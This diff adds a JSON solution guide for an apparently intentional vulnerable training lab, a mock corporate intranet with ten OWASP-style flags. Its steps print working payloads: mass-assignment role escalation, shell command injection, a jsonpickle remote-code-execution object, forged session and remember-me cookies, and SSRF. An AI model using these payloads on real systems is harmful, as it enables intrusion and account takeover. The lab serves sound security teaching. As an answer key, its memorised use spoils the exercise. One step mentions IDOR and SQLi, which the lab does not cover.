@@ -1,0 +1,109 @@
+{
+  "lab": "Corptal",
+  "intro": "Corporate HR/intranet portal. 10 flags. Start as employee jdoe / Summer2024.",
+  "order": "A05 → A03 → A02 → A08 → A06/A09 (admin) · A07, A01, A04, A10 need only an employee login.",
+  "vulns": [
+    {
+      "code": "A01", "name": "Broken Access Control (mass assignment)",
+      "where": "/lab3/profile",
+      "hint": "The profile edit form saves whatever fields you submit. It only shows 'full name' and 'title' — but the update also writes a 'role' field if you add one. So add one.",
+      "steps": [
+        "Log in as <code>jdoe</code> / <code>Summer2024</code> and open <b>Profile</b>.",
+        "The form normally posts <code>full_name</code> and <code>title</code>. Add an extra field <code>role=admin</code> (via browser dev-tools, Burp, or curl):",
+        "<code>curl -b cookie.txt --data 'full_name=John&amp;role=admin' /lab3/profile</code>",
+        "Your stored role becomes <code>admin</code> — the flag confirms the privilege escalation (a field you were never meant to control)."
+      ]
+    },
+    {
+      "code": "A02", "name": "Cryptographic Failures",
+      "where": "employee directory dump",
+      "hint": "The 'SSO password vault' stores passwords as base64. Find where the employee table leaks, then decode one.",
+      "steps": [
+        "An HR export was left public: fetch <code>/lab3/export/staff.csv</code>.",
+        "Find the <code>svc_backup</code> row and copy its <code>password_enc</code> value.",
+        "Base64-decode it (<code>echo &lt;value&gt; | base64 -d</code>) — the decoded 'password' is the flag."
+      ]
+    },
+    {
+      "code": "A03", "name": "Injection (OS command injection)",
+      "where": "/lab3/diagnostics",
+      "hint": "The IT 'network diagnostics' tool runs ping on the host you type — by gluing your input straight into a shell command. Append your own command after it.",
+      "steps": [
+        "Open <b>Diagnostics</b> from the dashboard (<code>/lab3/diagnostics</code>) and ping <code>127.0.0.1</code> to see it work.",
+        "Now chain a second command. On the Linux server the separator is <code>;</code>:",
+        "<code>127.0.0.1; cat secret_a03.txt</code>  (or <code>127.0.0.1; id</code> to prove code execution)",
+        "The extra command's output appears below the ping result — the file contents are the flag."
+      ]
+    },
+    {
+      "code": "A04", "name": "Insecure Design (expense self-approval)",
+      "where": "/lab3/expenses",
+      "hint": "Anyone can hit the approve endpoint. Is there anything stopping you from approving an expense you submitted yourself?",
+      "steps": [
+        "Log in and submit a large expense (e.g. amount <code>50000</code>) at <code>/lab3/expenses</code>.",
+        "Approve your own claim via the <b>Approve</b> link (<code>/lab3/expenses/approve/&lt;id&gt;</code>).",
+        "No segregation of duties is enforced — the flag appears."
+      ]
+    },
+    {
+      "code": "A05", "name": "Security Misconfiguration",
+      "where": "/lab3/.git/config",
+      "hint": "The whole .git directory got deployed to the web root. Also check /.env.",
+      "steps": [
+        "Fetch <code>/lab3/.git/config</code> — it leaks the repo remote (with a token) and the flag.",
+        "Fetch <code>/lab3/.env</code> — it leaks <code>SECRET_KEY=corptal-intranet-prod-secret</code>, which you'll need for A08."
+      ]
+    },
+    {
+      "code": "A06", "name": "Vulnerable & Outdated Components (RCE)",
+      "where": "/lab3/admin/import", "depends": "A08",
+      "hint": "You need admin first (A08). The org-chart importer parses JSON with an outdated <code>jsonpickle</code>, which rebuilds arbitrary Python objects (py/object, py/reduce) → RCE.",
+      "steps": [
+        "With admin access (A08), open <b>Import org chart</b> (<code>/lab3/admin/import</code>).",
+        "Submit a malicious jsonpickle document that calls a function to read a file:",
+        "<code>{\"py/reduce\": [{\"py/function\": \"builtins.eval\"}, {\"py/tuple\": [\"open('secret_a06.txt').read()\"]}]}</code>",
+        "The parsed result shows the file contents = flag. (Swap <code>builtins.eval</code> for <code>subprocess.check_output</code> to run shell commands.)"
+      ]
+    },
+    {
+      "code": "A07", "name": "Identification & Authentication Failures (forged token)",
+      "where": "/lab3/profile",
+      "hint": "Tick 'remember me' at login and inspect the new cookie. It's just base64(username) with no signature — re-encode it for someone else.",
+      "steps": [
+        "Log in with <b>Remember me</b> ticked; note the <code>remember</code> cookie is <code>base64(username)</code>.",
+        "Forge it for the CEO: set <code>remember</code> to <code>base64('ceo')</code> (e.g. <code>printf ceo | base64</code>).",
+        "Reload <code>/lab3/profile</code> — you're now the CEO and the flag is in the profile note."
+      ]
+    },
+    {
+      "code": "A08", "name": "Software & Data Integrity Failures (forged session)",
+      "where": "/lab3/admin",
+      "hint": "The Flask SESSION cookie IS signed — but you found the SECRET_KEY in A05. Re-sign a session that says you're an admin.",
+      "steps": [
+        "Recover <code>SECRET_KEY=corptal-intranet-prod-secret</code> from A05 (or A03).",
+        "Forge an admin session cookie, e.g. with flask-unsign:",
+        "<code>flask-unsign --sign --cookie \"{'username':'attacker','role':'admin'}\" --secret 'corptal-intranet-prod-secret'</code>",
+        "Set the result as your <code>session</code> cookie and open <code>/lab3/admin</code> — the flag is shown (and admin tools unlock for A06/A09)."
+      ]
+    },
+    {
+      "code": "A09", "name": "Security Logging & Monitoring Failures",
+      "where": "/lab3/admin/audit", "depends": "A08",
+      "hint": "As admin, read the audit log. Where are all the things you just did?",
+      "steps": [
+        "With admin access (A08), open <code>/lab3/admin/audit</code>.",
+        "Your IDOR, SQLi, self-approval and session forgery were never logged — the note about descoped logging contains the flag."
+      ]
+    },
+    {
+      "code": "A10", "name": "Server-Side Request Forgery (SSRF)",
+      "where": "/lab3/import-photo",
+      "hint": "The 'import profile photo from URL' feature fetches any URL from the server. Reach something internal.",
+      "steps": [
+        "Log in and open <b>Import profile photo</b> (<code>/lab3/import-photo</code>).",
+        "Enter the internal endpoint: <code>http://127.0.0.1:8003/internal/hr</code>.",
+        "The fetched content contains the flag."
+      ]
+    }
+  ]
+}
